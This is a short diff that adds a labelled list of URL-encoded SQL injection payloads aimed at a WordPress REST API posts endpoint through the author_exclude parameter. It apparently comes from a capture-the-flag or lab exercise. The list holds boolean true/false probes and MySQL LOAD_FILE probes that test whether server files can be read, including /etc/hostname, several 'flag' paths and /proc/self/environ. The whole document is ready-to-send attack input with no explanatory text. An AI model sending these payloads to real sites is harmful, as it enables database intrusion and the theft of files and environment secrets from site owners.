@@ -1,0 +1,9 @@
+p2only	/wp/v2/posts/999999?author_exclude=0))--%20-
+p2t	/wp/v2/posts/999999?author_exclude=0))%20AND%201%3D1--%20-
+p2f	/wp/v2/posts/999999?author_exclude=0))%20AND%201%3D2--%20-
+lf_host	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Fetc%2Fhostname'))%3E0--%20-
+lf_tmpf	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Ftmp%2Fflag'))%3E0--%20-
+lf_root	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Froot%2Fflag'))%3E0--%20-
+lf_www	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Fvar%2Fwww%2Fhtml%2Fflag'))%3E0--%20-
+lf_app	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Fapp%2Fflag'))%3E0--%20-
+lf_env	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(LOAD_FILE('%2Fproc%2Fself%2Fenviron'))%3E0--%20-
